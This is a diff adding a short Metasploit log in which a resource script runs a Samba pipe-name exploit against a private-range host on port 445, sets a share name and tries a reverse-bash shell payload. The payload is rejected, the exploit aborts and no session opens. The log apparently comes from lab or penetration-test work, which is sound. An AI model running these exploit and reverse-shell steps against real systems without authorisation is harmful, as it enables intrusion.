@@ -1,0 +1,25 @@
+msf_rc=0 (samba_pipename)
+[-] The value specified for PAYLOAD is not valid.
+[-] 192.168.56.20:445 - No suitable share and path were found, try setting SMB_SHARE_NAME and SMB_FOLDER
+[-] 192.168.56.20:445 - Exploit aborted due to failure: no-target: No matching target
+[*] Exploit completed, but no session was created.
+--- samba_pipename full log tail
+RPORT => 445
+resource (/tmp/p2/samba_pipename.rc)> set SMB_SHARE_NAME public
+SMB_SHARE_NAME => public
+resource (/tmp/p2/samba_pipename.rc)> set PAYLOAD cmd/unix/reverse_bash
+[-] The value specified for PAYLOAD is not valid.
+resource (/tmp/p2/samba_pipename.rc)> run
+[-] 192.168.56.20:445 - No suitable share and path were found, try setting SMB_SHARE_NAME and SMB_FOLDER
+[-] 192.168.56.20:445 - Exploit aborted due to failure: no-target: No matching target
+[*] Exploit completed, but no session was created.
+resource (/tmp/p2/samba_pipename.rc)> sleep 30
+resource (/tmp/p2/samba_pipename.rc)> sessions -l
+
+Active sessions
+===============
+
+No active sessions.
+
+resource (/tmp/p2/samba_pipename.rc)> exit -y
+
